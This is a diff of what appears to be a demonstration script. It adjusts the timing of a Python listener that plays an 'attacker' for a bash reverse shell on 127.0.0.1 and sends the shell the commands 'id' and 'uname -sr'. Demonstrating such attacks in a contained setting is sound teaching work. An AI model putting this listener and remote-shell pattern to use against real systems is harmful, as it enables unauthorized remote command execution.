@@ -16,7 +16,7 @@ trap 'rm -rf "$tmp"' EXIT
 step "1. Reverse shell: bash connects to an 'attacker' on 127.0.0.1:$PORT and runs its commands"
 # The attacker listener sends two harmless commands and prints what comes back.
 python3 - "$PORT" <<'EOF' &
-import socket, sys, time
+import socket, sys
 s = socket.socket()
 s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
 s.bind(("127.0.0.1", int(sys.argv[1])))
@@ -24,8 +24,8 @@ s.listen(1)
 s.settimeout(10)
 conn, _ = s.accept()
 conn.sendall(b"id\nuname -sr\nexit\n")
-time.sleep(1)
-conn.settimeout(1)
+# Read until the shell runs "exit" and closes the connection (at most 8 s).
+conn.settimeout(8)
 out = b""
 try:
     while chunk := conn.recv(4096):
